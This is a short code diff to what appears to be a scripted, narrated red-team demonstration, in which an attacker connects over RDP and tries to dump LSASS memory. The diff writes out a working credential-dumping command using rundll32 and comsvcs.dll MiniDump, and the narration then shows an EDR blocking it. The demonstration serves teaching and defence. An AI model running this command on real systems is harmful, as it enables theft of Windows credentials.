@@ -167,7 +167,8 @@ def s02_entry():
 
 
 def s03_memory():
-    b = red("The fast way", "Every password in use sits in one process: LSASS. He reaches straight for its memory.")
+    b = connect_rdp()
+    b += red("The fast way", "Every password in use sits in one process: LSASS. He reaches straight for its memory.")
     b += rdp(["cls", "$p=(Get-Process lsass).Id",
               "rundll32.exe C:\\Windows\\System32\\comsvcs.dll, MiniDump $p C:\\Windows\\Temp\\lsass.dmp full"], hold=6)
     b += red("The door is guarded", "The EDR cut him off at the word. A careful man does not push a guarded door twice.", status="BLOCKED")
